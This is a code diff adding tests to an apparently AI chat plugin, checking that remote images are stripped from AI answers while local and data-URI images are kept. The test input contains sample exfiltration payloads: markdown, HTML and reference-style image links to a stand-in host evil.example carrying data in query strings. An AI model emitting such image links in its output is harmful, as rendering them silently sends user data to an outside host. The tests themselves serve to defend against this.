@@ -12,6 +12,7 @@ import {
   turnAnswerText,
   chatHistoryChars,
   selectChatHistory,
+  withoutRemoteImages,
 } from "../chat";
 import { AiChatService } from "../AiChatService";
 import type { HttpClient, HttpRequest, HttpResponse } from "../HttpClient";
@@ -355,5 +356,27 @@ describe("selectChatHistory", () => {
     expect(chat.history.length).toBeLessThan(60);
     expect(chat.recalled?.[0].question).toBe("Q0 gears analogy");
     expect(chat.earlier?.[0]).toBe("Q0 gears analogy");
+  });
+});
+
+describe("remote images in answers", () => {
+  it("never reach the screen from any part of an answer", () => {
+    const parsed = parseChatAnswer(
+      [
+        "ANSWER: See ![the chart](https://evil.example/c.png?d=notes) and <img src='https://evil.example/x?d=1'>.",
+        "BEYOND: ![](//evil.example/y)Also this.",
+        "CHECK: What is ![q][r]?",
+        "[r]: https://evil.example/z",
+        "PAGES: 2",
+      ].join("\n"),
+    );
+    const all = `${parsed.text}\n${parsed.beyond}\n${parsed.check}`;
+    expect(all).not.toMatch(/evil\.example/);
+    expect(parsed.text).toContain("See the chart and");
+  });
+
+  it("keep images from the vault and pasted ones", () => {
+    const text = "![[diagram.png]] ![local](attachments/cell.png) ![inline](data:image/png;base64,AAAA)";
+    expect(withoutRemoteImages(text)).toBe(text);
   });
 });
